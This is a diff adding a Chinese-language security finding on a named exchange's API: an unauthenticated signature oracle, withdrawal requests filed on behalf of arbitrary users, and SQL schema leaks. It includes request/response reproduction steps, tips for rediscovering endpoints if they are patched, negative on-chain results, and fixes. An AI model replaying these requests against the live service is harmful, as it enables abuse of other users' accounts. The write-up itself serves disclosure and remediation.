@@ -1,0 +1,168 @@
+# api.web3fund.top 闪兑/提现「签名预言机」零鉴权
+
+## 0. 一句话
+
+后端把「给链上交易签授权」当成一个公开的无状态函数：任何人给一个 0x 地址和数量，就能拿到
+BackendSigner 签出的完整闪兑参数与 65 字节 ECDSA 签名，全程无 Token、无会话、无资产校验。
+withdraw 侧同病，且可替任意 user 地址发起提现请求。
+
+## 1. 前置条件
+
+- 目标：`https://api.web3fund.top`（打 API 子域；h5.web3fund.top 只是静态壳）
+- 无需账号 / Cookie / Authorization
+- 一个任意 0x 地址（建议新生成、零资产的地址做探针）
+- BSC RPC：目标 `/api/config/system` 会下发 `rpc_urls_bsc-mainnet`（key 属泄露凭据，此处脱敏）
+- 建议 `curl --noproxy '*'`，避免本地代理篡改回包
+
+## 2. 基线：证明探针地址确实零资产
+
+```http
+GET /api/user/0x<PROBE_ADDR> HTTP/1.1
+Host: api.web3fund.top
+Accept: application/json
+```
+
+```json
+HTTP 200
+{"totalEarned":"0","totalDeposited":"0","deposits":[],"...":"..."}
+```
+
+判据：`totalEarned=0`、`totalDeposited=0`、`deposits=[]`。
+这一步是后面「零余额也签发」结论的对照，少了它结论会被质疑成「隐藏余额」。
+本轮补充：`claimable?scope=wealth` 同样全 0，链上 `eth_getBalance` = `0x0`。
+
+## 3. 闪兑签名预言机
+
+```http
+POST /api/sell/signature HTTP/1.1
+Host: api.web3fund.top
+Content-Type: application/json
+
+{"address":"0x<PROBE_ADDR>","amount":"1"}
+```
+
+实测返回（2026-11-10，零余额受控地址）：
+
+```json
+HTTP 200
+{
+  "success": true,
+  "meaaAmountWei": "1000000000000000000",
+  "grossUsdtAmountWei": "1000000000000000000",
+  "minUsdtAmountOutWei": "900000000000000000",
+  "feeBps": "1000",
+  "requestId": "0x90bf21ac…bdae",
+  "deadline": "1794277944",
+  "signature": "0x40f6ef23…d067…c71c"
+}
+```
+
+字段语义（按金额/比例反推，非文档）：
+- `amount` 为请求的 MEAA 记账数量，`meaaAmountWei = amount × 10^18`
+- `feeBps = 1000` → 10% 手续费；`minUsdtAmountOutWei = 0.9 × amount × 10^18`
+- `requestId` / `deadline` / `signature` 组成链上可校验的授权三元组；`signature` 为 65 字节 r||s||v
+
+关键点：**同一个零资产地址，没有任何 MEAA、没有任何存款，仍然拿到了签名。**
+
+## 4. 签名真实性：EIP-712 本地复算，signer = backendSigner()
+
+不能只看「返回了一个 65 字节串」就下结论，必须验证它密码学有效。
+
+步骤：
+1. 读/取 `SWAP_TYPEHASH`（实测 `0x7481d03a…`）与 `domainSeparator`（本轮实测 `0x3…f9c10…`，完整值以链上 view 为准）。
+2. 按 EIP-712 组装 `SwapRequest(...)` struct hash → `digest = keccak256("\x19\x01" || domainSeparator || structHash)`。
+3. `eth_account.Account.recover_message(encode_defunct(digest), signature=sig)`。
+4. 得到 `0xe678d7d20ecad32cf81a1f2d7cac512dddea96c6`，与合约 `backendSigner()` 返回值一致。
+
+判定：签名由后端签名密钥真实产生，不是占位串。这一步把「接口只是返回随机 hex」的误判排除掉。
+
+## 5. 链上边界（已证否，别重复踩）
+
+拿到真签名 ≠ 能提钱，三条独立的墙：
+
+1) **签名绑定 msg.sender**
+   同一份 calldata/data 调 `swapMeaaForUsdt`：
+   - `from = 0x<PROBE_ADDR>` → 合约不报签名错，进入下一步业务校验
+   - `from = 0x000000000000000000000000000000000000dEaD` → `execution reverted: Invalid swap signature: 0x08c379a0…`
+   - `from = 0x33C7…Ea3c`（归集地址）→ 同上
+   结论：签名 digest 内含 msg.sender，不能换地址重放。
+
+2) **零余额/零授权被 ERC20 拦下**
+   `from = 0x<PROBE_ADDR>` 的 eth_call 返回：
+   ```
+   {"error":{"code":3,"message":"execution reverted: 0xfb8f41b2…"}}
+   ```
+   解码为 `ERC20InsufficientAllowance(spender=WealthManager, allowance=0, needed=1e18)`。
+   合约要先 `transferFrom(msg.sender → 0x90D9…1ba34)` 拉 1e18 MEAA，零授权地址直接 revert。
+   注意：**回执里出现 revert 不等于签名无效**，要按 selector 解码区分「签名错」与「余额/授权不足」。
+
+3) **无 gas 无法广播**
+   `eth_getBalance(0x<PROBE_ADDR>, latest)` = `0x0`，受控地址连交易都发不出去。
+   即使前两步被绕过，也需要目标链上有 gas 的地址才能实测端到端。
+
+因此本条的实锤范围到「公开签名预言机 + 可代任意用户发起提现请求 + SQL 结构泄露」为止，
+「持签名自行上链取走池内资金」在本次被明确证否（详见 negative 条目
+`web3fund-signature-msg-sender-bound-cannot-replay`）。
+
+## 6. 提现签名 / withdraw_request 写入面
+
+```http
+POST /api/withdraw/signature HTTP/1.1
+Host: api.web3fund.top
+Content-Type: application/json
+
+{"user":"0x<ANY_USER_ADDR>","scope":"all"}
+```
+
+两种实测回显，都说明请求已到达业务逻辑（无鉴权层拦截）：
+
+1. 零可提现地址（正常路径）：
+```json
+HTTP 400
+{"success":false,"error":"No withdrawable amount"}
+```
+
+2. `scope=wealth` 时以数据库异常回显表结构：
+```json
+HTTP 500
+{"success":false,"error":"could not execute batch; SQL [insert into withdraw_request (amount, assetType, createdAt, deadline, meaLockAmount, meaUnlockTime, minUsdtAmountOut, nonce, requestId, signature, status, txHash, updatedAt, userAddress, id) values (?, ...)]; constraint [null]; nested exception is org.hibernate.exception.ConstraintViolationException: could not execute batch"}
+```
+
+第 2 种最具说服力：匿名调用直接落到 `withdraw_request` 的 INSERT，并把表名/列名/ORM 异常
+原文回显。`user` 字段完全由调用方指定，即第三方可替任意用户发起提现请求。
+（前序 task#198 另见过有可签内容时的 400 + `status":"CONFIRM_TIMEOUT` 回显，说明会推进到广播态逻辑。）
+
+## 7. 判据速查
+
+| 观察 | 结论 |
+|---|---|
+| `GET /api/user/<addr>` 全 0 + `deposits:[]` | 干净探针，基线成立 |
+| `POST /api/sell/signature` 200 + signature 65B | 零鉴权签名预言机 |
+| EIP-712 recover signer == `backendSigner()` | 签名真实，非占位 |
+| 同 data 换 from → `Invalid swap signature` | 签名绑 msg.sender（不可重放） |
+| from=探针 → `0xfb8f41b2`/ERC20InsufficientAllowance | 零余额不可上链利用 |
+| withdraw `scope=all` → 400 `No withdrawable amount` | 已进业务层，但服务端拒签 |
+| withdraw `scope=wealth` → 500 `insert into withdraw_request ...` | 无鉴权直达落库 + 表结构泄露 |
+| `eth_getBalance` = 0x0 | 受控地址无 gas，不能广播 |
+
+## 8. 常见失败原因
+
+- **打到 h5.web3fund.top**：静态壳返回 HTML/404，必须用 api 子域。
+- **接口已收紧**：401/403/404 → 去 h5 前端 JS 里 grep `/api/sell`、`/api/withdraw` 找新路径/参数名。
+- **200 但没有签名字段**：正文是 HTML/空对象 → 打到 CDN catch-all，检查 `content-type`。
+- **本机代理**：TLS 重置、回包被替换 → `curl --noproxy '*'`。
+- **地址格式**：必须是 0x + 40 hex；带校验和不影响，缺位/多字符会 400。
+- **把 revert 当成签名失败**：先看 revert selector；`0xfb8f41b2` 是 allowance 不足，`0x08c379a0`+字符串才是 Invalid signature。
+
+## 9. 修复建议
+
+- 签名接口强制身份绑定：Token/会话 → 从服务端取 `msg.sender`，忽略请求体里的 `address`/`user`。
+- 签前做资产校验：`balanceOf` / 内部账本必须 ≥ 请求数量，`claimable` > 0 才允许提现签名。
+- 签名 digest 内绑定 `msg.sender` + 一次性 `requestId` + 短 `deadline`，链上校验并消费 nonce。
+- 禁止把数据库异常原文回显给客户端（统一 500 + 内部日志）。
+
+## 10. 来源与版本
+
+- 产品：web3fund.top（自研 C 端交易所 h5 + api.web3fund.top）
+- 涉及合约：WealthManager / MEAA（地址取自 `/api/config/network`，此处不写具体值）
+- 无 CVE；非公开组件。前序记录 task#198，本轮复核 task#245 / finding#222。
